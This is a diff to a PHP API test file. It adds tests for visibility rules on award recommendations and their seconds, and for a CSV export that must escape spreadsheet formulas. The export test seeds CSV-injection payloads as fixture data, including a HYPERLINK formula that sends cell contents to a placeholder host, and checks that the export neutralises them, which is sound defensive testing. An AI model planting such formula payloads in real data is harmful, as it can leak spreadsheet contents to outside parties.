@@ -36,6 +36,8 @@ final class RecommendationsTest extends ApiTestCase
     private int $privAward;
     /** @var array<string,int> */
     private array $rec = [];
+    /** @var array<string,int> */
+    private array $sec = [];
 
     protected function setUp(): void
     {
@@ -82,6 +84,10 @@ final class RecommendationsTest extends ApiTestCase
         $this->rec['pubDismissed'] = $r($this->pubRecipient, $this->pubAward, 7, "{$this->tag} DISMISSED-REASON", '2026-09-01', ['deleted_at' => '2026-11-20 10:00:00', 'deleted_by' => $this->pubOfficer]);
         $this->rec['priv'] = $r($this->privRecipient, $this->privAward, 3, "{$this->tag} PRIVATE-REASON", '2026-11-02');
         $this->rec['privAnon'] = $r($this->privRecipient, $this->privAward, 4, "{$this->tag} PRIVANON-REASON", '2026-11-03', ['mask_giver' => 1, 'deleted_at' => '2026-11-21 10:00:00', 'deleted_by' => $this->privOfficer]);
+        $sec = fn (int $rec, int $who, string $notes) => $this->fx->insert('recommendation_seconds', ['recommendations_id' => $rec, 'supporter_mundane_id' => $who, 'notes' => $notes, 'created_at' => '2026-11-05 12:00:00']);
+        $this->sec['pub'] = $sec($this->rec['pub'], $this->pubOfficer, "{$this->tag} PUB-SECOND");
+        $this->sec['pubHidden'] = $sec($this->rec['pubHidden'], $this->pubOfficer, "{$this->tag} HIDDEN-SECOND");
+        $this->sec['priv'] = $sec($this->rec['priv'], $this->privOfficer, "{$this->tag} PRIV-SECOND");
     }
 
     protected function tearDown(): void
@@ -131,6 +137,9 @@ final class RecommendationsTest extends ApiTestCase
         $this->assertBoundary('getRecommendationsCount', [], null, ['kingdom_id' => $this->pubKingdom]);
         $this->assertBoundary('listRecommendationsDeleted', [], null, ['scope_type' => 'kingdom', 'scope_id' => $this->pubKingdom]);
         $this->assertBoundary('listRecommendationsPeers', [], null, ['player_id' => $this->pubRecipient, 'kingdom_award_id' => $this->pubAward]);
+        $this->assertBoundary('getRecommendation', ['recommendation_id' => $this->rec['pub']]);
+        $this->assertBoundary('listRecommendationSeconds', ['recommendation_id' => $this->rec['pub']]);
+        $this->assertBoundary('getRecommendationsExportCsv', [], null, ['kingdom_id' => $this->pubKingdom]);
     }
 
     // ---- GET /recommendations: the kingdom gate ---------------------------------------------------------------
@@ -334,6 +343,131 @@ final class RecommendationsTest extends ApiTestCase
         $this->assertSame([['date_recommended' => '2026-10-01', 'is_anonymous' => true, 'recommended_by_persona' => null]], $anon);
         $this->assertSame([], $this->ok('/v2/recommendations/peers', 'RecommendationPeer', $q(5), $this->stranger)['data'], 'Monarchy Only stays hidden');
         $this->assertCount(1, $this->ok('/v2/recommendations/peers', 'RecommendationPeer', $q(5), $this->pubOfficer)['data']);
+    }
+
+    // ---- /recommendations/{recommendation_id} -----------------------------------------------------------------
+
+    public function testGetFollowsMonarchyOnlyAndTheKingdomGate(): void
+    {
+        $path = fn (string $k) => '/v2/recommendations/' . $this->rec[$k];
+        $this->assertProblem($this->get($path('pub')), 401, 'actor_required');
+        $d = $this->ok($path('pub'), 'Recommendation', [], $this->stranger)['data'];
+        $this->assertSame($this->rec['pub'], $d['recommendation_id']);
+        $this->assertSame($this->pubRecipient, $d['player_id']);
+        $this->assertSame($this->author, $d['recommended_by_id']);
+        $this->assertSame(1, $d['seconds_count']);
+        $this->assertSame('2026-11-01', $d['date_recommended']);
+        $this->assertArrayNotHasKey('is_snoozed', $d);
+
+        // Monarchy Only: 404 (never 403) for everyone it is not meant for, the recipient included
+        foreach ([$this->stranger, $this->farOfficer, $this->privOfficer, $this->pubRecipient] as $actor) {
+            $r = $this->get($path('pubHidden'), [], $actor);
+            $this->assertProblem($r, 404, 'not_found');
+            $this->assertStringNotContainsString('HIDDEN-REASON', (string) $r->body);
+        }
+        $this->assertSame('kingdom', $this->ok($path('pubHidden'), 'Recommendation', [], $this->pubOfficer)['data']['monarchy_only']);
+        $this->ok($path('pubHidden'), 'Recommendation', [], $this->author);
+
+        // private kingdom: officers with create authority, admins and the author only
+        foreach ([$this->stranger, $this->farOfficer, $this->pubOfficer, $this->privRecipient] as $actor) {
+            $r = $this->get($path('priv'), [], $actor);
+            $this->assertProblem($r, 404, 'not_found');
+            $this->assertStringNotContainsString('PRIVATE-REASON', (string) $r->body);
+        }
+        foreach ([$this->privOfficer, $this->admin, $this->author] as $actor) {
+            $this->assertSame($this->rec['priv'], $this->ok($path('priv'), 'Recommendation', [], $actor)['data']['recommendation_id']);
+        }
+
+        // anonymous recommender masked except for an admin with admin:read
+        $this->assertNull($this->ok($path('pubAnon'), 'Recommendation', [], $this->pubOfficer)['data']['recommended_by_id']);
+        $this->assertSame($this->author, $this->ok($path('pubAnon'), 'Recommendation', [], $this->admin, self::ADMIN_KEY)['data']['recommended_by_id']);
+
+        // dismissed and unknown: 404 for an officer too
+        $this->assertProblem($this->get($path('pubDismissed'), [], $this->pubOfficer), 404, 'not_found');
+        $this->assertProblem($this->get('/v2/recommendations/2147000000', [], $this->admin, self::ADMIN_KEY), 404, 'not_found');
+        $this->assertProblem($this->get($path('pub'), [], $this->stranger, self::NO_SCOPE_KEY), 403, 'insufficient_scope');
+    }
+
+    // ---- /recommendations/{recommendation_id}/seconds ---------------------------------------------------------
+
+    public function testSecondsOnlyAfterTheParentIsVisible(): void
+    {
+        $path = fn (string $k) => '/v2/recommendations/' . $this->rec[$k] . '/seconds';
+        $this->assertProblem($this->get($path('pub')), 401, 'actor_required');
+        $body = $this->ok($path('pub'), 'RecommendationSecond', [], $this->stranger);
+        $this->assertSame([$this->sec['pub']], array_column($body['data'], 'second_id'));
+        $this->assertSame($this->pubOfficer, $body['data'][0]['supporter_id']);
+        $this->assertSame("{$this->tag} PUB-SECOND", $body['data'][0]['notes']);
+        $this->assertSame('2026-11-05T', substr((string) $body['data'][0]['created_at'], 0, 11));
+        $this->assertSame(1, $body['meta']['count']);
+
+        foreach ([[$path('pubHidden'), 'HIDDEN-SECOND', [$this->stranger, $this->farOfficer]], [$path('priv'), 'PRIV-SECOND', [$this->stranger, $this->farOfficer, $this->pubOfficer]]] as [$p, $canary, $refused]) {
+            foreach ($refused as $actor) {
+                $r = $this->get($p, [], $actor);
+                $this->assertProblem($r, 404, 'not_found');
+                $this->assertStringNotContainsString($canary, (string) $r->body);
+            }
+        }
+        $this->assertSame([$this->sec['pubHidden']], array_column($this->ok($path('pubHidden'), 'RecommendationSecond', [], $this->pubOfficer)['data'], 'second_id'));
+        $this->assertSame([$this->sec['priv']], array_column($this->ok($path('priv'), 'RecommendationSecond', [], $this->privOfficer)['data'], 'second_id'));
+        $this->assertProblem($this->get($path('pubDismissed'), [], $this->pubOfficer), 404, 'not_found');
+        $this->assertProblem($this->get('/v2/recommendations/2147000000/seconds', [], $this->stranger), 404, 'not_found');
+    }
+
+    // ---- /recommendations/export.csv --------------------------------------------------------------------------
+
+    public function testExportIsForCourtOfficersAndEscapesFormulas(): void
+    {
+        $awardId = (int) $this->pdo->query('SELECT award_id FROM ' . DB_PREFIX . 'kingdomaward WHERE kingdomaward_id = ' . $this->pubAward)->fetchColumn();
+        $evil = $this->fx->player(['persona' => '@evil ' . $this->tag, 'kingdom_id' => $this->pubKingdom, 'park_id' => $this->pubPark, 'has_heraldry' => 0, 'has_image' => 0, 'is_legend' => 0, 'waivered' => 0, 'suspended_at' => null, 'suspension' => '']);
+        foreach (['=HYPERLINK("http://x/?"&A1,"y")', '+1+1', '-2+3', "\tTAB"] as $i => $reason) {
+            $this->fx->insert('recommendations', ['mundane_id' => $evil, 'kingdomaward_id' => $this->pubAward, 'award_id' => $awardId, 'rank' => 1 + $i,
+                'recommended_by_id' => $this->author, 'date_recommended' => '2026-08-0' . (1 + $i), 'mask_giver' => 0, 'reason' => $reason]);
+        }
+        $q = ['kingdom_id' => $this->pubKingdom];
+        $this->assertProblem($this->get('/v2/recommendations/export.csv', $q), 401, 'actor_required');
+        foreach ([$this->stranger, $this->farOfficer, $this->privOfficer, $this->pubRecipient] as $actor) {
+            $this->assertProblem($this->get('/v2/recommendations/export.csv', $q, $actor), 403, 'forbidden');
+        }
+        $this->assertProblem($this->get('/v2/recommendations/export.csv', ['kingdom_id' => 2147000000], $this->pubOfficer), 404, 'not_found');
+
+        $r = $this->get('/v2/recommendations/export.csv', $q, $this->pubOfficer);
+        $this->assertSame(200, $r->status, (string) $r->body);
+        $this->assertStringStartsWith('text/csv', $this->header($r, 'Content-Type'));
+        $this->assertStringContainsString('attachment; filename="recommendations-kingdom-' . $this->pubKingdom . '-', $this->header($r, 'Content-Disposition'));
+        $csv = $this->streamBody($r);
+        $this->assertStringStartsWith("\xEF\xBB\xBFRecipient,Park,Award", $csv);
+        $rows = array_map(static fn (string $l) => str_getcsv($l, ',', '"', ''), array_filter(explode("\n", substr($csv, 3))));
+        $cells = array_merge(...array_values($rows));
+        foreach (['\'=HYPERLINK("http://x/?"&A1,"y")', "'+1+1", "'-2+3", "'@evil {$this->tag}"] as $want) {
+            $this->assertContains($want, $cells);
+        }
+        foreach ($cells as $c) {
+            $this->assertFalse($c !== '' && str_contains("=+-@\t\r", $c[0]), 'unescaped formula cell: ' . $c);
+        }
+        $this->assertStringContainsString('HIDDEN-REASON', $csv, 'the kingdom officer sees Monarchy Only rows');
+        $this->assertStringNotContainsString('DISMISSED-REASON', $csv);
+        $this->assertStringContainsString('Anonymous', $csv);
+        $this->assertStringContainsString('Kingdom', $csv, 'the Monarchy Only column is filled');
+
+        // the sensitive-read audit tags the export by its operation id (P2-37)
+        $st = $this->pdo->prepare('SELECT operation, actor_mundane_id FROM ' . DB_PREFIX . 'api_audit WHERE request_id = ?');
+        $st->execute([$this->lastRequest->requestId]);
+        $this->assertSame(['operation' => 'getRecommendationsExportCsv', 'actor_mundane_id' => $this->pubOfficer], array_map(fn ($v) => is_numeric($v) ? (int) $v : $v, (array) $st->fetch(PDO::FETCH_ASSOC)));
+
+        // a park export by a stranger to that park: refused; by the kingdom officer: the park's rows only
+        $this->assertProblem($this->get('/v2/recommendations/export.csv', ['park_id' => $this->privPark], $this->pubOfficer), 403, 'forbidden');
+        $park = $this->streamBody($this->get('/v2/recommendations/export.csv', ['park_id' => $this->privPark], $this->privOfficer));
+        $this->assertStringContainsString("{$this->tag} Priv Recipient", $park);
+        $this->assertStringNotContainsString("{$this->tag} Pub Recipient", $park);
+    }
+
+    private function streamBody(\Ork\Api\Kernel\Response $r): string
+    {
+        $this->assertNotNull($r->emit, 'a stream response');
+        ob_start();
+        ($r->emit)();
+        return (string) ob_get_clean();
     }
 
     private function member(array $body, int $recId): array
